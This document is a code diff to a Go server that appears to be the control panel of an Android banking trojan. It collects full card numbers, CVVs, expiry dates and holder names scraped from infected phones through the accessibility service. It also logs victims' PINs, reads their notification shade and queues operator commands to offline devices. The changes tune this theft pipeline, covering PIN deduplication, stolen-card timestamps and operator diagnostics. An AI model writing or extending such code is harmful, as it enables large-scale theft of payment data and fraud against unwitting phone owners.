@@ -697,24 +697,31 @@ func eventTimestampMs(v any) int64 {
 // only the first record is kept. The comparison uses the server receive time so a wrong
 // device clock cannot hide a duplicate; records without rx_at fall back to at.
 func duplicatePin(prev []PinRecord, rxAt, pin, pkg string) bool {
-	if len(prev) == 0 {
-		return false
-	}
-	last := prev[0]
-	if last.Pin != pin || last.Pkg != pkg {
-		return false
-	}
-	prevRx := last.RxAt
-	if prevRx == "" {
-		prevRx = last.At
-	}
-	pa, errA := time.Parse(time.RFC3339, prevRx)
 	pb, errB := time.Parse(time.RFC3339, rxAt)
-	if errA != nil || errB != nil {
+	if errB != nil {
 		return false
 	}
-	delta := pb.Sub(pa)
-	return delta > -8*time.Second && delta < 8*time.Second
+	// An interleaved code from another app must not hide the duplicate, so scan
+	// the recent window instead of only the newest record.
+	for i := 0; i < len(prev) && i < 8; i++ {
+		last := prev[i]
+		if last.Pin != pin || last.Pkg != pkg {
+			continue
+		}
+		prevRx := last.RxAt
+		if prevRx == "" {
+			prevRx = last.At
+		}
+		pa, errA := time.Parse(time.RFC3339, prevRx)
+		if errA != nil {
+			continue
+		}
+		delta := pb.Sub(pa)
+		if delta > -3*time.Second && delta < 3*time.Second {
+			return true
+		}
+	}
+	return false
 }
 
 func eventAt(payload map[string]any) string {
@@ -758,33 +765,46 @@ func notifSeedResult(uid, at string, payload map[string]any) (map[string]any, []
 		ok = v
 	}
 	reason, _ := payload["error"].(string)
-	if !ok && reason == "" {
-		reason = "read_failed"
+	if !ok {
+		switch reason {
+		case "listener_disconnected", "permission_missing", "read_failed":
+		default:
+			reason = "read_failed"
+		}
+	}
+	if len(notifs) > notifSeedMax {
+		notifs = notifs[:notifSeedMax]
+	}
+	recs := make([]NotifRecord, 0, len(notifs))
+	if ok {
+		for _, n := range notifs {
+			nm, ok2 := n.(map[string]interface{})
+			if !ok2 {
+				continue
+			}
+			rec := NotifRecord{At: at}
+			rec.Pkg = capString(strField(nm, "pkg"), 200)
+			rec.App = capString(strField(nm, "app"), 100)
+			rec.Title = capString(strField(nm, "title"), 300)
+			rec.Text = capString(strField(nm, "text"), 1000)
+			if ts, ok3 := nm["ts"].(float64); ok3 && ts > 0 {
+				rec.At = time.UnixMilli(int64(ts)).UTC().Format(time.RFC3339)
+			}
+			recs = append(recs, rec)
+		}
 	}
 	result := map[string]any{
 		"type": "event", "event": "notif_seed_result", "id": uid,
-		"ok": ok, "error": reason, "count": len(notifs),
-	}
-	if !ok {
-		return result, nil
-	}
-	recs := make([]NotifRecord, 0, len(notifs))
-	for _, n := range notifs {
-		nm, ok2 := n.(map[string]interface{})
-		if !ok2 {
-			continue
-		}
-		rec := NotifRecord{At: at}
-		rec.Pkg, _ = nm["pkg"].(string)
-		rec.App, _ = nm["app"].(string)
-		rec.Title, _ = nm["title"].(string)
-		rec.Text, _ = nm["text"].(string)
-		if ts, ok3 := nm["ts"].(float64); ok3 && ts > 0 {
-			rec.At = time.UnixMilli(int64(ts)).UTC().Format(time.RFC3339)
-		}
-		recs = append(recs, rec)
+		"ok": ok, "error": reason, "count": len(recs),
 	}
 	return result, recs
+}
+
+func capString(v string, max int) string {
+	if len(v) <= max {
+		return v
+	}
+	return strings.ToValidUTF8(v[:max], "")
 }
 
 // stampEventTime keeps the device capture time when sane and always adds the
@@ -1176,6 +1196,8 @@ type deviceListRow struct {
 	DeviceState string             `json:"device_state,omitempty"`
 	CustomName  string             `json:"custom_name,omitempty"`
 	HasFcm      bool               `json:"has_fcm,omitempty"`
+	DiagDropped int64              `json:"diag_dropped,omitempty"`
+	DiagFailed  int64              `json:"diag_failed,omitempty"`
 }
 
 // snapshotForUserLocked builds a role-filtered snapshot; under h.mu.
@@ -1197,6 +1219,10 @@ func (h *Hub) snapshotForUserLocked(u *User) devicesMessage {
 		displayName := d.Name
 		if d.CustomName != "" {
 			displayName = d.CustomName
+		}
+		var dropped, failed int64
+		if h.diagStore != nil {
+			dropped, failed = h.diagStore.Stats(d.Uid)
 		}
 		msg.List = append(msg.List, deviceListRow{
 			ID:          d.Uid,
@@ -1236,6 +1262,8 @@ func (h *Hub) snapshotForUserLocked(u *User) devicesMessage {
 			DeviceState: d.DeviceState,
 			CustomName:  d.CustomName,
 			HasFcm:      d.FcmToken != "",
+			DiagDropped: dropped,
+			DiagFailed:  failed,
 		})
 	}
 	// Remote devices that are missing from the local DB.
@@ -1996,8 +2024,10 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 			}
 			h.mu.Lock()
 			if uid, ok := h.connUid[conn]; ok {
+				h.stampEventTime(payload)
+				at := eventAt(payload)
 				if h.notifArchive != nil {
-					rec := NotifRecord{At: time.Now().UTC().Format(time.RFC3339)}
+					rec := NotifRecord{At: at, RxAt: eventRxAt(payload, at)}
 					rec.Pkg, _ = payload["pkg"].(string)
 					rec.App, _ = payload["app"].(string)
 					rec.Title, _ = payload["title"].(string)
@@ -2373,12 +2403,17 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 			// result, so an unavailable listener is not shown as "no notifications".
 			at := time.Now().UTC().Format(time.RFC3339)
 			result, recs := notifSeedResult(targetUID, at, payload)
+			if h.dbg != nil {
+				h.dbg.Add(targetUID, DbgNotifRead, map[string]any{
+					"ok": result["ok"], "error": result["error"], "count": result["count"],
+				})
+			}
 			uid2 := targetUID
 			arch := h.notifArchive
 			if len(recs) > 0 && arch != nil {
 				go func() {
 					for _, r := range recs {
-						arch.Append(uid2, r)
+						arch.AppendSeed(uid2, r)
 					}
 					h.mu.Lock()
 					h.eventToUILocked(result, uid2)
@@ -2420,7 +2455,12 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 				if raw, err := base64.StdEncoding.DecodeString(data); err == nil {
 					if h.diagStore != nil {
 						// Reassembly writes the whole file: keep it off h.mu.
-						go h.diagStore.SaveChunk(uid, name, int(part), int(parts), raw)
+						store := h.diagStore
+						go func(name string, part, parts int, raw []byte) {
+							if _, done, err := store.SaveChunk(uid, name, part, parts, raw); done && err != nil {
+								store.FailPull(uid, err)
+							}
+						}(name, int(part), int(parts), raw)
 					}
 				}
 			}
@@ -2461,6 +2501,7 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 			}
 			if len(cards) > 0 {
 				at := eventAt(payload)
+				rxAt := eventRxAt(payload, at)
 				merged := false
 				for i := range d.BankScrapes {
 					if d.BankScrapes[i].Pkg != pkg {
@@ -2481,12 +2522,13 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 						}
 					}
 					d.BankScrapes[i].At = at
+					d.BankScrapes[i].RxAt = rxAt
 					merged = true
 					break
 				}
 				if !merged {
 					d.BankScrapes = append([]BankScrapeRecord{{
-						At: at, Pkg: pkg, Accounts: []BankAccount{}, Cards: cards,
+						At: at, RxAt: rxAt, Pkg: pkg, Accounts: []BankAccount{}, Cards: cards,
 					}}, d.BankScrapes...)
 					if len(d.BankScrapes) > maxBankScrapePersist {
 						d.BankScrapes = d.BankScrapes[:maxBankScrapePersist]
@@ -2499,7 +2541,7 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 					arch := h.cardArchive
 					for _, c := range cards {
 						rec := CardRecord{
-							At: at, Pkg: pkg, Pan: c.Pan, Masked: c.Number,
+							At: at, RxAt: rxAt, Pkg: pkg, Pan: c.Pan, Masked: c.Number,
 							Last4: cardLast4(c.Pan, c.Number), Brand: c.Brand,
 							Expiry: c.Expiry, Cvv: c.Cvv, Holder: c.Holder,
 							Partial: c.Partial, Origin: "a11y",
@@ -3014,10 +3056,12 @@ func (h *Hub) ServeUI(w http.ResponseWriter, r *http.Request, user *User) {
 				if !writeDevice(d.conn, d, cmd) {
 					// The socket died under the write: keep the command queued.
 					wakeToken = h.queueCommandLocked(uid, cmd)
+					notifReadQueuedLocked(cli, uid, cmd, "device_offline")
 					log.Printf("cmd %v -> %s (write failed, queued) by %s", cmd["action"], uid, user.Nick)
 				}
 			} else {
 				wakeToken = h.queueCommandLocked(uid, cmd)
+				notifReadQueuedLocked(cli, uid, cmd, "device_offline")
 				log.Printf("cmd %v -> %s (queued, offline) by %s", cmd["action"], uid, user.Nick)
 			}
 		} else if fromUidKey {
@@ -3049,6 +3093,18 @@ func (h *Hub) ServeUI(w http.ResponseWriter, r *http.Request, user *User) {
 			}(uid, wakeToken)
 		}
 	}
+}
+
+// notifReadQueuedLocked tells the panel right away that a curtain read could
+// not run. The command stays queued; a later device answer overwrites this.
+func notifReadQueuedLocked(cli *UIClient, uid string, cmd map[string]any, reason string) {
+	if action, _ := cmd["action"].(string); action != "read_notifs" {
+		return
+	}
+	cli.pushMsg(map[string]any{
+		"type": "event", "event": "notif_seed_result", "id": uid,
+		"ok": false, "error": reason, "count": 0,
+	})
 }
 
 // ---------------------------------------------------------------------------
